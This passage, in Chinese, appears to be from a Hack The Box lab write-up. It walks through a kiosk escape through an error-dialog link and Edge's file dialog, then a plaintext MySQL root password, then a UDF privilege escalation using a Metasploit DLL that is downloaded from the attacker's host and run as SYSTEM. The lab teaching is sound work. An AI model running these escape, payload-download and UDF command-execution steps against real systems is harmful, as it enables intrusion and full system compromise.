+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span><span class="attr">&quot;success&quot;</span><span class="punctuation">:</span><span class="literal"><span class="keyword">true</span></span><span class="punctuation">,</span><span class="attr">&quot;powered&quot;</span><span class="punctuation">:</span><span class="literal"><span class="keyword">false</span></span><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>这就是这题的题眼。</strong> 推理链条是：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">1. 扫描仪是「可远程断电」的独立设备</span><br><span class="line">2. kiosk 的 SCAN BADGE 硬依赖这个设备</span><br><span class="line">3. 设备断电 → 操作必然失败</span><br><span class="line">4. 失败必然走错误处理分支</span><br><span class="line">5. kiosk 类应用的错误处理，几乎必然带一个「联系工作人员」超链接</span><br><span class="line">6. 该链接若用系统浏览器打开 → 浏览器就是逃逸出口</span><br></pre></td></tr></table></figure>
+
+<p>不需要读源码就能推出来。<strong>产品设计的两难</strong>：kiosk 面向的是不会用电脑的旅客，出错时唯一合理的 UX 就是”弹框 + 告诉你去找人”，而”联系人”必然是个链接。</p>
+<h3 id="4-4-弹窗-→-Edge-→-Ctrl-O"><a href="#4-4-弹窗-→-Edge-→-Ctrl-O" class="headerlink" title="4.4 弹窗 → Edge → Ctrl+O"></a>4.4 弹窗 → Edge → Ctrl+O</h3><p>关掉扫描仪之后，回到 kiosk 点 <code>STAFF LOGIN</code> → <code>SCAN BADGE</code>。</p>
+<p>屏幕中央弹出一个模态错误框：</p>
+<p><img src="/images/HTB-Touch-06-scanner-error.png" alt="Nexion DocReader SR-4200 的系统级错误框：Error Code SCN-ERR-4092，Device NX-SR-2024-0042，正文末尾带一个蓝色超链接 support.nexionsystems.com&#x2F;docreader&#x2F;troubleshoot" loading='lazy'></p>
+<p><strong>注意到这个框不是应用内的 HTML 弹层，是操作系统的原生对话框</strong>——右上角有标题栏、关闭按钮，说明 kiosk 应用是通过 <code>MessageBox</code>&#x2F;<code>TaskDialog</code> 这类 Win32 API 弹的。而框里那个蓝色超链接，点下去会走 <code>ShellExecute</code>。</p>
+<p>框背后的 kiosk 界面也印证了这一点：<code>Staff Authentication</code> 面板上写着 <code>Scanner offline</code>，配一个绿色的 <code>TRY AGAIN</code>。<strong>扫描仪一关，整条业务流就死了</strong>——这正是我们要的。</p>
+<p>现在点那个超链接：</p>
+<p><img src="/images/HTB-Touch-07-edge-open.png" alt="点了支持链接之后系统 Edge 被拉起来，地址栏是 support.nexionsystems.com&#x2F;docreader&#x2F;troubleshoot；因为靶机没有外网，页面显示 You&#39;re not connected（DNS_PROBE_FINISHED_NO_INTERNET）" loading='lazy'></p>
+<p>页面加载失败无所谓——<strong>我们要的从来不是那个页面，是浏览器这个进程本身。</strong> 并且它是被 <code>ShellExecute</code> 以普通用户身份拉起来的独立进程，拥有完整的桌面权限，不受 kiosk 应用那层壳的任何限制。</p>
+<blockquote>
+<p><strong>这就是逃逸的本质</strong>：kiosk 应用主动把”系统浏览器”这个拥有完整文件系统权限的程序借给了你。</p>
+</blockquote>
+<p>浏览器里按 <code>Ctrl+O</code>，弹出 Windows 原生”打开文件”对话框：</p>
+<p><img src="/images/HTB-Touch-08-open-dialog.png" alt="Edge 的 Ctrl+O 打开文件对话框，左侧是 This PC &#x2F; Network，地址栏已定位到 Windows &gt; System32，底部 File name 输入框和 Open 按钮" loading='lazy'></p>
+<p><strong>这个对话框不是浏览器的一部分，是 <code>explorer.exe</code>&#x2F;<code>comdlg32.dll</code> 提供的系统组件</strong>，它具备完整的文件系统浏览能力，而且能从文件名框直接执行程序——注意它甚至没有按文件类型过滤（右侧下拉是 <code>All files</code>）。</p>
+<p>找到cmd.exe回车。</p>
+<p>回车之后<strong>没有直接弹出 cmd 窗口</strong>，而是 Edge 弹了一个下载提示，把 <code>cmd.exe</code> “下载”到了：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">C:\Users\KioskUser\Downloads\cmd.exe</span><br></pre></td></tr></table></figure>
+
+<p>然后在 Downloads 面板里点 <code>Open file</code> 才真正跑起来。</p>
+<p>最终得到一个普通 cmd 窗口：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">C:\Users\KioskUser\Downloads&gt;</span><br></pre></td></tr></table></figure>
+
+<p><code>user.txt</code> 就在 <code>C:\Users\KioskUser\Desktop\user.txt</code>，直接打开即可读取。</p>
+<hr>
+<h2 id="5-权限枚举"><a href="#5-权限枚举" class="headerlink" title="5. 权限枚举"></a>5. 权限枚举</h2><p>cmd 窗口拿在手上，先开个 PowerShell 干活（cmd 里敲 <code>powershell</code> 即可，此时身份是 <code>kiosk-042\kioskuser</code>）。</p>
+<h3 id="5-1-先看权限，决定整条路线"><a href="#5-1-先看权限，决定整条路线" class="headerlink" title="5.1 先看权限，决定整条路线"></a>5.1 先看权限，决定整条路线</h3><figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">whoami /priv</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">SeChangeNotifyPrivilege          Bypass traverse checking          Enabled</span><br><span class="line">SeUndockPrivilege                Remove computer from docking      Disabled</span><br><span class="line">SeIncreaseWorkingSetPrivilege    Increase a process working set    Disabled</span><br><span class="line">SeTimeZonePrivilege              Change the time zone              Disabled</span><br></pre></td></tr></table></figure>
+
+<p><strong>这一条输出直接砍掉了两条大路：</strong></p>
+<ul>
+<li><strong>没有 <code>SeImpersonatePrivilege</code></strong> → Potato 全家桶（JuicyPotato &#x2F; RoguePotato &#x2F; PrintSpoofer &#x2F; GodPotato）全部无效。这是新手最常犯的错：看到 Windows + 低权限就想上 Potato，结果 <code>whoami /priv</code> 一看根本没这权限。</li>
+<li><strong>没有 <code>SeDebugPrivilege</code></strong> → 不能 <code>OpenProcess</code> 到 SYSTEM 进程，LSASS dump、<code>procdump</code>、<code>MiniDumpWriteDump</code> 这条路也断了。</li>
+</ul>
+<p>剩下的方向就明确了：<strong>找配置错误</strong>（可写服务、可写路径、硬编码凭据、未引号服务路径、AlwaysInstallElevated）。</p>
+<h3 id="5-2-进程与端口"><a href="#5-2-进程与端口" class="headerlink" title="5.2 进程与端口"></a>5.2 进程与端口</h3><figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">netstat <span class="literal">-ano</span> | findstr LISTEN</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">TCP  0.0.0.0:135      556</span><br><span class="line">TCP  0.0.0.0:445</span><br><span class="line">TCP  0.0.0.0:3389     3628</span><br><span class="line">TCP  0.0.0.0:5985</span><br><span class="line">TCP  0.0.0.0:8443</span><br><span class="line">TCP  0.0.0.0:33060    3456</span><br><span class="line">TCP  127.0.0.1:3306  3456    ← MySQL，只监听本地</span><br><span class="line">TCP  127.0.0.1:3001  5140    ← 后端 API，只监听本地</span><br></pre></td></tr></table></figure>
+
+<p>两个内网服务跳出来：<strong>3306 (mysqld) 和 3001</strong>。3306 是这题的终点，3001 是 kiosk 自己的后端（<code>HTBAirwaysKiosk</code> 进程）。</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">tasklist /svc | findstr /i <span class="string">&quot;mysql kiosk sysmon&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p>看到 <code>Sysmon64.exe</code>、<code>WinDefend</code>、<code>HTBAirwaysKiosk</code>、<code>esbuild</code>（说明 kiosk 是 node 打包的 Electron&#x2F;Tauri 类应用）。</p>
+<h3 id="5-3-关键发现：ProgramData-里的明文密码"><a href="#5-3-关键发现：ProgramData-里的明文密码" class="headerlink" title="5.3 关键发现：ProgramData 里的明文密码"></a>5.3 关键发现：ProgramData 里的明文密码</h3><figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">Get-ChildItem</span> C:\ProgramData <span class="literal">-Recurse</span> <span class="literal">-Include</span> *.bat,*.ps1,*.config,*.ini <span class="literal">-ErrorAction</span> SilentlyContinue</span><br></pre></td></tr></table></figure>
+
+<p>在 <code>C:\ProgramData\HTB Airways\</code> 下找到一个定时任务脚本 <code>refresh-dates.bat</code>：</p>
+<figure class="highlight bat"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">@<span class="built_in">echo</span> off</span><br><span class="line"><span class="function">C:\<span class="title">MySQL</span>\<span class="title">bin</span>\<span class="title">mysql.exe</span> -<span class="title">u</span> <span class="title">root</span> -<span class="title">pHTB</span>@<span class="title">irw4ys_DB</span>!2026 -<span class="title">e</span> &quot;<span class="title">UPDATE</span> <span class="title">airports</span> <span class="title">SET</span> <span class="title">last_sync</span>=<span class="title">NOW</span>();&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>MySQL root 明文密码。</strong> 而且这个位置很值得记：<code>C:\ProgramData</code> 默认对所有认证用户可读（<code>CREATOR OWNER</code> + <code>Users:(RX)</code>），是 Windows 上最容易漏的凭据藏匿点之一。HTB 里出现的频率极高。</p>
+<hr>
+<h2 id="6-MySQL-UDF-提权"><a href="#6-MySQL-UDF-提权" class="headerlink" title="6. MySQL UDF 提权"></a>6. MySQL UDF 提权</h2><h3 id="6-1-先确认三个前提"><a href="#6-1-先确认三个前提" class="headerlink" title="6.1 先确认三个前提"></a>6.1 先确认三个前提</h3><p>拿到 MySQL root 不等于 SYSTEM。要先验证三件事：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sc qc MySQL80</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">SERVICE_START_NAME : LocalSystem</span><br><span class="line">BINARY_PATH_NAME   : C:\MySQL\bin\mysqld.exe --defaults-file=C:\MySQL\my.ini MySQL80</span><br></pre></td></tr></table></figure>
+
+<p><strong>① mysqld 以 LocalSystem 运行</strong>——这是提权成立的地基。</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">icacls C:\MySQL\lib\plugin</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">C:\MySQL\lib\plugin NT AUTHORITY\Authenticated Users:(I)(M)</span><br><span class="line">                    NT AUTHORITY\SYSTEM:(I)(F)</span><br><span class="line">                    BUILTIN\Administrators:(I)(F)</span><br></pre></td></tr></table></figure>
+
+<p><strong>② plugin 目录对任意认证用户可写</strong>（<code>(I)(M)</code> &#x3D; 继承的修改权限）。这是配置错误。</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> version(), @<span class="variable">@secure_file_priv</span>, @<span class="variable">@plugin_dir</span>;</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">8.0.42   |  NULL                        |  C:\MySQL\lib\plugin\</span><br></pre></td></tr></table></figure>
+
+<p><strong>③ 有 FILE + CREATE 权限</strong>（root 默认有）。注意 <code>secure_file_priv = NULL</code> <strong>不影响 UDF</strong>——它只约束 <code>INTO OUTFILE</code> 和 <code>LOAD_FILE</code>，而 UDF 走的是 <code>LoadLibrary</code>，是完全不同的机制。很多人看到 <code>secure_file_priv=NULL</code> 就放弃，是误判。</p>
+<h3 id="6-2-udf64-dll-到底是什么"><a href="#6-2-udf64-dll-到底是什么" class="headerlink" title="6.2 udf64.dll 到底是什么"></a>6.2 udf64.dll 到底是什么</h3><p>用的是 Metasploit 自带的那份：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cp</span> /usr/share/metasploit-framework/data/exploits/mysql/lib_mysqludf_sys_64.dll /tmp/www/udf64.dll</span><br></pre></td></tr></table></figure>
+
+<p><strong>7168 字节，UPX 3.91 压缩</strong>（时间戳 2017-12-06）。脱壳后 10752 字节：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">upx -d udf64.dll -o udf_unpacked.dll</span><br></pre></td></tr></table></figure>
+
+<p>导出表：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">lib_mysqludf_sys_info    sys_eval    sys_get    sys_bineval</span><br><span class="line">      _init/_deinit        _init       _init        _init</span><br><span class="line">                        sys_exec    sys_set</span><br><span class="line">                          _init       _init</span><br></pre></td></tr></table></figure>
+
+<p>导入表才是关键：</p>
+<table>
+<thead>
+<tr>
+<th>DLL</th>
+<th>导入</th>
+<th>用途</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>KERNEL32.DLL</code></td>
+<td><code>VirtualAlloc</code>, <code>CreateThread</code>, <code>WaitForSingleObject</code>, <code>TerminateProcess</code></td>
+<td>分配<strong>可执行内存</strong>并起线程 → 跑机器码</td>
+</tr>
+<tr>
+<td><code>MSVCR80.dll</code></td>
+<td><code>system</code>, <code>_popen</code>, <code>_pclose</code>, <code>getenv</code>, <code>fgets</code>, <code>strncpy</code></td>
+<td>调用 cmd、捕获输出</td>
+</tr>
+</tbody></table>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">LANG=C objdump -p udf_unpacked.dll | grep -A30 <span class="string">&quot;DLL Name: MSVCR80&quot;</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>六个函数的分工：</strong></p>
+<table>
+<thead>
+<tr>
+<th>函数</th>
+<th>实现</th>
+<th>效果</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>sys_eval(cmd)</code></td>
+<td><code>_popen(cmd,&quot;r&quot;)</code> + <code>fgets</code> 循环读</td>
+<td><strong>执行并回显输出</strong></td>
+</tr>
+<tr>
+<td><code>sys_exec(cmd)</code></td>
+<td><code>system(cmd)</code></td>
+<td>执行，只返回退出码</td>
+</tr>
+<tr>
+<td><code>sys_bineval(hex)</code></td>
+<td><code>VirtualAlloc(PAGE_EXECUTE_READWRITE)</code> → 拷 shellcode → <code>CreateThread</code></td>
+<td>直接跑任意 shellcode</td>
+</tr>
+<tr>
+<td><code>sys_get(name)</code></td>
+<td><code>getenv(name)</code></td>
+<td>读环境变量</td>
+</tr>
+<tr>
+<td><code>sys_set(name,val)</code></td>
+<td><code>SetEnvironmentVariableA</code></td>
+<td>写环境变量</td>
+</tr>
+<tr>
+<td><code>lib_mysqludf_sys_info()</code></td>
+<td>返回版本串</td>
+<td>验证加载成功</td>
+</tr>
+</tbody></table>
+<h3 id="6-3-为什么这条链能到-SYSTEM"><a href="#6-3-为什么这条链能到-SYSTEM" class="headerlink" title="6.3 为什么这条链能到 SYSTEM"></a>6.3 为什么这条链能到 SYSTEM</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">mysqld.exe 以 LocalSystem 运行</span><br><span class="line">        ↓</span><br><span class="line">LoadLibrary(&quot;C:\MySQL\lib\plugin\udf64.dll&quot;)  ← 加载进 mysqld 的地址空间</span><br><span class="line">        ↓</span><br><span class="line">同一进程 = 同一访问令牌</span><br><span class="line">        ↓</span><br><span class="line">sys_eval 里调 _popen() → CreateProcess(&quot;cmd.exe /c ...&quot;)</span><br><span class="line">        ↓</span><br><span class="line">子进程默认继承父令牌 → cmd.exe 以 nt authority\system 运行</span><br></pre></td></tr></table></figure>
+
+<p><strong>漏洞不在 DLL 里</strong>，而在”高权限服务 + 可写插件目录”的组合。DLL 只是一个把”进程内代码执行”翻译成”SQL 函数调用”的转接器。</p>
+<h3 id="6-4-MySQL-的-UDF-机制（为什么-CREATE-FUNCTION-就能加载任意代码）"><a href="#6-4-MySQL-的-UDF-机制（为什么-CREATE-FUNCTION-就能加载任意代码）" class="headerlink" title="6.4 MySQL 的 UDF 机制（为什么 CREATE FUNCTION 就能加载任意代码）"></a>6.4 MySQL 的 UDF 机制（为什么 <code>CREATE FUNCTION</code> 就能加载任意代码）</h3><figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">CREATE</span> <span class="keyword">FUNCTION</span> sys_eval <span class="keyword">RETURNS</span> STRING SONAME <span class="string">&#x27;udf64.dll&#x27;</span>;</span><br></pre></td></tr></table></figure>
+
+<p>这一句做了三件事：</p>
+<ol>
+<li><strong>拼路径</strong>：<code>@@plugin_dir</code> + <code>\</code> + <code>udf64.dll</code> → <code>C:\MySQL\lib\plugin\udf64.dll</code></li>
+<li><strong>加载</strong>：调用 Windows <code>LoadLibrary()</code> 把 DLL 映射进 mysqld 进程（Linux 上是 <code>dlopen()</code>）</li>
+<li><strong>符号绑定</strong>：按约定找 <code>sys_eval_init</code>（首次调用的初始化，校验参数）、<code>sys_eval</code>（每次执行）、<code>sys_eval_deinit</code>（卸载）</li>
+</ol>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">-- init 函数里的校验就体现为这些报错</span></span><br><span class="line">Expected exactly <span class="keyword">one</span> string type <span class="keyword">parameter</span></span><br><span class="line"><span class="keyword">No</span> arguments allowed (udf: lib_mysqludf_sys_info)</span><br><span class="line">lib_mysqludf_sys version <span class="number">0.0</span><span class="number">.4</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>整个机制没有签名校验、没有路径白名单、不检查 DLL 内容。</strong> 这是 MySQL 的设计（UDF 的初衷是让 DBA 用 C 写高性能函数），但也意味着：<strong>谁能写 <code>plugin_dir</code>，谁就能在数据库进程里执行任意代码</strong>。</p>
+<h3 id="6-5-操作步骤"><a href="#6-5-操作步骤" class="headerlink" title="6.5 操作步骤"></a>6.5 操作步骤</h3><p><strong>① 传 DLL 到靶机</strong></p>
+<p>445 不通、WinRM 不通，只能从攻击机拉。开个 http 服务分发：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cd</span> /tmp/www &amp;&amp; python3 -m http.server 8000</span><br></pre></td></tr></table></figure>
+
+<p>（DLL 就用 metasploit 自带那个：<code>cp /usr/share/metasploit-framework/data/exploits/mysql/lib_mysqludf_sys_64.dll /tmp/www/udf64.dll</code>）</p>
+<p>靶机侧：</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">cd</span> C:\Users\KioskUser\Downloads</span><br><span class="line">curl.exe <span class="literal">-s</span> <span class="literal">-o</span> udf64.dll http://<span class="number">10.10</span>.<span class="number">16.195</span>:<span class="number">8000</span>/udf64.dll</span><br><span class="line">(<span class="built_in">Get-Item</span> udf64.dll).Length    <span class="comment"># 7168 才说明完整</span></span><br></pre></td></tr></table></figure>
+
+<p>两个坑：</p>
+<ul>
+<li><p><strong><code>curl.exe</code> 是唯一可靠的下载工具。</strong> PowerShell 的 <code>(New-Object Net.WebClient).DownloadString(...)</code> 会报 <code>Unable to connect to the remote server</code>——它走 .NET 的 HTTP 栈，会尝试系统代理设置（靶机上配了 WinHTTP 代理&#x2F;自动发现），而 <code>curl.exe</code> 直连不走代理。同样地，<code>Invoke-WebRequest</code> 也经常因为这个原因连不上监听器。</p>
+</li>
+<li><p><strong>小文件能过、7KB 的 DLL 过不去 → 先怀疑 MTU。</strong> OpenVPN 的 <code>tun0</code> 默认 MTU 1500，UDP 封装后实际可用载荷更小，大包被中间设备悄悄丢弃，表现为”连接建立、请求发出、然后卡死或 0 字节”，而且<strong>不报错</strong>（<code>curl</code> 会静默截断）。解决：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">sudo</span> ip <span class="built_in">link</span> <span class="built_in">set</span> dev tun0 mtu 1200</span><br></pre></td></tr></table></figure>
+
+<p><strong>经验规律：小数据能过、大文件过不了 → 先查 MTU，别急着怀疑防火墙或程序 bug。</strong> 验证方法 <code>ping -s 1400 -M do &lt;target&gt;</code> 二分探。</p>
+</li>
+</ul>
+<p><strong>② 拷到 plugin 目录</strong></p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">Copy-Item</span> C:\Users\KioskUser\Downloads\udf64.dll C:\MySQL\lib\plugin\udf64.dll</span><br></pre></td></tr></table></figure>
+
+<blockquote>
+<p><strong>坑</strong>：<code>cmd</code> 的 <code>copy</code> 在这里<strong>静默失败</strong>（返回成功但文件没写进去，可能是路径权限或 AV 干预），改用 PowerShell 的 <code>Copy-Item</code> 才成功。遇到”复制成功但文件不存在”时换 PowerShell cmdlet 试试。</p>
+</blockquote>
+<p><strong>③ 建函数</strong></p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">mysql -u root -p<span class="string">&#x27;HTB@irw4ys_DB!2026&#x27;</span></span><br></pre></td></tr></table></figure>
+
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">CREATE</span> <span class="keyword">FUNCTION</span> sys_eval <span class="keyword">RETURNS</span> STRING SONAME <span class="string">&#x27;udf64.dll&#x27;</span>;</span><br><span class="line"><span class="comment">-- Query OK, 0 rows affected (0.04 sec)</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>④ 执行</strong></p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> sys_eval(<span class="string">&#x27;whoami&#x27;</span>);</span><br></pre></td></tr></table></figure>
+
+<h3 id="6-6-坑一：反斜杠被转义吞掉"><a href="#6-6-坑一：反斜杠被转义吞掉" class="headerlink" title="6.6 坑一：反斜杠被转义吞掉"></a>6.6 坑一：反斜杠被转义吞掉</h3><p>第一次读 root.txt 写成：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> sys_eval(<span class="string">&#x27;type C:\Users\Administrator\Desktop\root.txt&#x27;</span>);</span><br></pre></td></tr></table></figure>
+
+<p>结果报”找不到文件”。<strong>原因：MySQL 字符串里 <code>\U</code>、<code>\A</code>、<code>\D</code>、<code>\r</code>、<code>\t</code> 都是转义序列</strong>，<code>\U</code> 不是合法转义会被吞成 <code>U</code>，于是路径变成：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">C:UsersAdministratorDesktopoot.txt</span><br></pre></td></tr></table></figure>
+
+<p>而 <code>C:Users</code> 在 cmd 里被解释成”<code>C:</code> 盘的当前目录”（即 <code>C:\MySQL\data</code>），所以它列的根本是别的目录。</p>
+<p>正确写法是<strong>双反斜杠</strong>：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> sys_eval(<span class="string">&#x27;type C:\\Users\\Administrator\\Desktop\\root.txt&#x27;</span>);</span><br></pre></td></tr></table></figure>
+
+<p>或者改用正斜杠（Windows 的 <code>cmd</code> 也认）：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> sys_eval(<span class="string">&#x27;type C:/Users/Administrator/Desktop/root.txt&#x27;</span>);</span><br></pre></td></tr></table></figure>
+
+<h3 id="6-7-坑二：结果变成-0x-十六进制串"><a href="#6-7-坑二：结果变成-0x-十六进制串" class="headerlink" title="6.7 坑二：结果变成 0x 十六进制串"></a>6.7 坑二：结果变成 0x 十六进制串</h3><p>执行成功，但输出是这样的：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">+---------------------------------------------------+</span><br><span class="line">| sys_eval(&#x27;whoami&#x27;)                                |</span><br><span class="line">+---------------------------------------------------+</span><br><span class="line">| 0x6E74205C7574686F726974795C73797374656D         |</span><br><span class="line">+---------------------------------------------------+</span><br></pre></td></tr></table></figure>
+
+<p><strong>不是没执行，是被转成了 hex。</strong> 实际在 mysql 客户端里长这样：</p>
+<p><img src="/images/HTB-Touch-04-mysql-sys-eval.png" alt="CREATE FUNCTION 建函数成功；两条 sys_eval 查询的返回值全部显示为 0x 开头的十六进制串，看不出执行结果" loading='lazy'></p>
+<p>两层原因：</p>
+<ol>
+<li><code>lib_mysqludf_sys</code> 返回的是 C 的 <code>char*</code>，包装成 <code>STRING_RESULT</code> 时<strong>没有声明字符集</strong>，MySQL 把它标成 charset 63（<code>binary</code>），类型上就是 BLOB。</li>
+<li><strong>MySQL 8.0.19 起，客户端 <code>--binary-as-hex</code> 默认值改成了 <code>true</code></strong>——只要列类型是 binary，客户端就自动按 <code>0x...</code> 显示。</li>
+</ol>
+<p><strong>三种解法：</strong></p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">-- 法一：强制转字符（推荐，不用重连）</span></span><br><span class="line"><span class="keyword">select</span> <span class="built_in">cast</span>(sys_eval(<span class="string">&#x27;whoami&#x27;</span>) <span class="keyword">as</span> <span class="type">char</span>(<span class="number">200</span>));</span><br><span class="line"><span class="keyword">select</span> <span class="keyword">convert</span>(sys_eval(<span class="string">&#x27;whoami&#x27;</span>) <span class="keyword">using</span> utf8mb4);</span><br><span class="line"></span><br><span class="line"><span class="comment">-- 法二：连客户端时关掉开关</span></span><br><span class="line"><span class="comment">-- mysql -u root -p&#x27;...&#x27; --binary-as-hex=0</span></span><br></pre></td></tr></table></figure>
+
+<p><strong>法三（最实用）：干脆不要回显，让 SQL 帮你写文件。</strong> 反正 UDF 已经能做任意事了，直接把输出重定向到可读目录：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> sys_exec(<span class="string">&#x27;cmd.exe /c whoami &gt; C:\\Users\\KioskUser\\Downloads\\out.txt 2&gt;&amp;1&#x27;</span>);</span><br></pre></td></tr></table></figure>
+
+<p>然后回到 PowerShell 会话 <code>type out.txt</code>，干净、不受客户端显示策略影响、也不受转义问题困扰。</p>
+<p>已经拿到 hex 的话，就地解码：</p>
+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="built_in">echo</span> 6E74205C7574686F726974795C73797374656D | xxd -r -p</span><br><span class="line"><span class="comment"># nt authority\system</span></span><br></pre></td></tr></table></figure>
+
+<p>或者在 MySQL 里：<code>select unhex(&#39;6E74...&#39;);</code></p>
+<h3 id="6-8-结果"><a href="#6-8-结果" class="headerlink" title="6.8 结果"></a>6.8 结果</h3><figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">select</span> <span class="built_in">cast</span>(sys_eval(<span class="string">&#x27;whoami&#x27;</span>) <span class="keyword">as</span> <span class="type">char</span>(<span class="number">100</span>));</span><br><span class="line"><span class="comment">-- nt authority\system</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">select</span> <span class="built_in">cast</span>(sys_eval(<span class="string">&#x27;type C:\\Users\\Administrator\\Desktop\\root.txt&#x27;</span>) <span class="keyword">as</span> <span class="type">char</span>(<span class="number">100</span>));</span><br></pre></td></tr></table></figure>
+
+<p><code>user.txt</code> 与 <code>root.txt</code> 均拿到。</p>
+<hr>
